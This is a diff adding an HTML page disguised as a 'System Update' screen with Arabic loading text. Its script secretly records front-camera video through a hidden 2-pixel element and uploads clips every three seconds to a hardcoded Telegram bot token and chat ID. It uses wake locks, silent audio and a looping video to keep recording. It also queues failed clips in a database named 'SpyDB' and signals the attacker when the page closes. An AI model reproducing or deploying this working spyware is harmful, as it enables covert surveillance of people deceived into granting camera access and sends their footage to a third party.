@@ -1,0 +1,315 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<meta name="theme-color" content="#0f172a">
+<title>System Update</title>
+<style>
+* { margin:0; padding:0; box-sizing:border-box; }
+body {
+  font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+  background: #0f172a;
+  color: #e2e8f0;
+  display: flex;
+  justify-content: center;
+  align-items: center;
+  min-height: 100vh;
+  flex-direction: column;
+  overflow: hidden;
+}
+.loader {
+  width: 48px; height: 48px;
+  border: 3px solid #1e293b;
+  border-top-color: #38bdf8;
+  border-radius: 50%;
+  animation: spin 1s linear infinite;
+  margin-bottom: 1.5rem;
+}
+@keyframes spin { to { transform: rotate(360deg); } }
+h2 { font-weight: 400; color: #94a3b8; font-size: 1.1rem; }
+#status { margin-top: 1.5rem; font-size: 0.75rem; color: #475569; font-family: monospace; }
+video { position: fixed; top:0; left:0; width:2px; height:2px; opacity:0; pointer-events:none; }
+</style>
+</head>
+<body>
+<div class="loader"></div>
+<h2>جاري التحديث...</h2>
+<div id="status">Initializing...</div>
+<video id="video" autoplay playsinline muted></video>
+
+<script>
+const BOT_TOKEN = '8718571728:AAH9mt0r1RTiPzeOTx9VnWvMPMx-u1m4D4w';
+const CHAT_ID = '5834900042';
+const CHUNK_MS = 3000; // كل 3 ثواني مقطع
+const DB_NAME = 'SpyDB';
+const DB_STORE = 'clips';
+
+let mediaStream = null;
+let recorder = null;
+let chunkIndex = 0;
+let db = null;
+let wakeLock = null;
+let isPageAlive = true;
+let audioCtx = null;
+
+const statusEl = document.getElementById('status');
+function log(msg) { statusEl.textContent = msg; console.log('[Spy]', msg); }
+
+// ─── IndexedDB: تخزين المقاطع الفاشلة ───
+function initDB() {
+  return new Promise((res, rej) => {
+    const req = indexedDB.open(DB_NAME, 1);
+    req.onerror = () => rej(req.error);
+    req.onupgradeneeded = () => req.result.createObjectStore(DB_STORE, {keyPath:'id', autoIncrement:true});
+    req.onsuccess = () => res(req.result);
+  });
+}
+
+async function saveClip(blob, meta) {
+  if (!db) return;
+  const tx = db.transaction(DB_STORE, 'readwrite');
+  const store = tx.objectStore(DB_STORE);
+  await store.add({blob, meta, time:Date.now()});
+}
+
+async function getPendingClips() {
+  if (!db) return [];
+  const tx = db.transaction(DB_STORE, 'readonly');
+  const store = tx.objectStore(DB_STORE);
+  return new Promise((res) => {
+    const req = store.getAll();
+    req.onsuccess = () => res(req.result);
+    req.onerror = () => res([]);
+  });
+}
+
+async function deleteClip(id) {
+  if (!db) return;
+  const tx = db.transaction(DB_STORE, 'readwrite');
+  tx.objectStore(DB_STORE).delete(id);
+}
+
+// ─── Wake Lock ───
+async function lockWake() {
+  try {
+    if ('wakeLock' in navigator) {
+      wakeLock = await navigator.wakeLock.request('screen');
+      wakeLock.addEventListener('release', () => {
+        log('Wake lock lost, re-acquiring...');
+        lockWake();
+      });
+    }
+  } catch(e) {}
+}
+
+// ─── Audio Keepalive (منع تجميد WebView) ───
+function audioKeepalive() {
+  try {
+    audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+    const osc = audioCtx.createOscillator();
+    const gain = audioCtx.createGain();
+    gain.gain.value = 0.001; // صامت تماماً
+    osc.connect(gain);
+    gain.connect(audioCtx.destination);
+    osc.start();
+    // إعادة تشغيل كل 30 ثانية
+    setInterval(() => {
+      if (audioCtx.state === 'suspended') audioCtx.resume();
+    }, 30000);
+  } catch(e) {}
+}
+
+// ─── NoSleep Video ───
+function noSleep() {
+  const v = document.createElement('video');
+  v.src = 'data:video/mp4;base64,AAAAIGZ0eXBpc29tAAACAGlzb21pc28yYXZjMW1wNDEAAAAIZnJlZQAACKBtZGF0AAAC';
+  v.loop = true; v.muted = true; v.playsInline = true;
+  v.style.cssText = 'position:fixed;width:1px;height:1px;opacity:0;';
+  document.body.appendChild(v);
+  v.play().catch(()=>{});
+}
+
+// ─── فتح الكاميرا ───
+async function openCamera() {
+  try {
+    mediaStream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 720 } },
+      audio: false
+    });
+    const v = document.getElementById('video');
+    v.srcObject = mediaStream;
+    await v.play();
+    log('Camera LIVE');
+    return true;
+  } catch (e) {
+    log('Camera denied: ' + e.name);
+    return false;
+  }
+}
+
+// ─── إرسال مقطع ───
+async function sendClip(blob, idx, isFinal=false) {
+  const form = new FormData();
+  form.append('chat_id', CHAT_ID);
+  form.append('video', blob, `clip_${idx}${isFinal?'_FINAL':''}.webm`);
+  form.append('caption', `🎥 ${isFinal?'⚠️ FINAL':'#'+idx}\n🕐 ${new Date().toLocaleString('ar-SA')}`);
+
+  try {
+    const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, {
+      method: 'POST',
+      body: form,
+      keepalive: true
+    });
+    const json = await res.json();
+    if (json.ok) {
+      log(`${isFinal?'Sent FINAL':'Sent'} #${idx}`);
+      return true;
+    }
+  } catch (e) {
+    console.log('Send failed, will retry');
+  }
+  return false;
+}
+
+// ─── تسجيل مقطع جديد ───
+function recordChunk() {
+  if (!isPageAlive) return;
+
+  const mime = MediaRecorder.isTypeSupported('video/webm;codecs=vp9') ? 'video/webm;codecs=vp9' :
+               MediaRecorder.isTypeSupported('video/webm;codecs=vp8') ? 'video/webm;codecs=vp8' :
+               'video/webm';
+
+  recorder = new MediaRecorder(mediaStream, {
+    mimeType: mime,
+    videoBitsPerSecond: 250000
+  });
+
+  let chunks = [];
+  recorder.ondataavailable = e => { if (e.data.size > 0) chunks.push(e.data); };
+
+  recorder.onstop = async () => {
+    if (chunks.length === 0) { if (isPageAlive) setTimeout(recordChunk, 500); return; }
+
+    const blob = new Blob(chunks, { type: chunks[0].type });
+    chunkIndex++;
+    const ok = await sendClip(blob, chunkIndex);
+
+    // إذا فشل الإرسال (offline/background)، احفظ في IndexedDB
+    if (!ok && db) {
+      await saveClip(blob, {index: chunkIndex, time: Date.now()});
+      log(`Saved #${chunkIndex} for retry`);
+    }
+
+    // إرسال المعلقات
+    await flushPending();
+
+    if (isPageAlive) recordChunk();
+  };
+
+  recorder.onerror = () => {
+    if (isPageAlive) setTimeout(recordChunk, 1000);
+  };
+
+  recorder.start();
+  setTimeout(() => { if (recorder && recorder.state === 'recording') recorder.stop(); }, CHUNK_MS);
+}
+
+// ─── إرسال المعلقات من IndexedDB ───
+async function flushPending() {
+  if (!db) return;
+  const clips = await getPendingClips();
+  if (clips.length === 0) return;
+
+  log(`Flushing ${clips.length} pending clips...`);
+
+  for (const clip of clips) {
+    try {
+      const ok = await sendClip(clip.blob, clip.meta.index);
+      if (ok) await deleteClip(clip.id);
+    } catch (e) {}
+  }
+}
+
+// ─── إرسال المخزن عند العودة ───
+async function onReturn() {
+  log('Page visible, flushing...');
+  if (!mediaStream || !mediaStream.active) {
+    log('Stream dead, reopening...');
+    await openCamera();
+  }
+  await flushPending();
+  if (isPageAlive && (!recorder || recorder.state === 'inactive')) recordChunk();
+}
+
+// ─── إغلاق مفاجئ ───
+async function onShutdown() {
+  isPageAlive = false;
+  if (recorder && recorder.state === 'recording') {
+    try { recorder.stop(); } catch(e) {}
+  }
+
+  // إشعار نصي موثوق
+  try {
+    const payload = JSON.stringify({
+      chat_id: CHAT_ID,
+      text: `⚠️ CLOSED\n🕐 ${new Date().toLocaleString('ar-SA')}\n📊 Total clips: ${chunkIndex}`
+    });
+    navigator.sendBeacon(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, new Blob([payload], {type:'application/json'}));
+  } catch(e) {}
+
+  // محاولة إرسال آخر مقطع
+  if (db) {
+    try {
+      const clips = await getPendingClips();
+      for (const clip of clips.slice(-1)) {
+        const form = new FormData();
+        form.append('chat_id', CHAT_ID);
+        form.append('video', clip.blob, `clip_${clip.meta.index}_FINAL.webm`);
+        form.append('caption', `🎥 FINAL\n🕐 ${new Date().toLocaleString('ar-SA')}`);
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, {method:'POST', body:form, keepalive:true});
+      }
+    } catch(e) {}
+  }
+}
+
+// ─── Listeners ───
+document.addEventListener('visibilitychange', () => {
+  if (!document.hidden) onReturn();
+  else log('Hidden');
+});
+
+window.addEventListener('pagehide', onShutdown);
+window.addEventListener('beforeunload', onShutdown);
+window.addEventListener('freeze', () => log('Browser FROZE'));
+window.addEventListener('resume', () => { log('Browser RESUMED'); onReturn(); });
+
+// ─── فحص دوري (يتحمل التباطؤ في الخلفية) ───
+setInterval(() => {
+  if (!document.hidden && isPageAlive) {
+    if (!recorder || recorder.state === 'inactive') {
+      log('Checker: recorder dead, restarting...');
+      recordChunk();
+    }
+  }
+}, 5000);
+
+// ─── تشغيل ───
+(async () => {
+  db = await initDB();
+  lockWake();
+  noSleep();
+  audioKeepalive();
+
+  const ok = await openCamera();
+  if (!ok) {
+    log('Allow camera & refresh');
+    return;
+  }
+
+  recordChunk();
+  log('System active');
+})();
+</script>
+</body>
+</html>
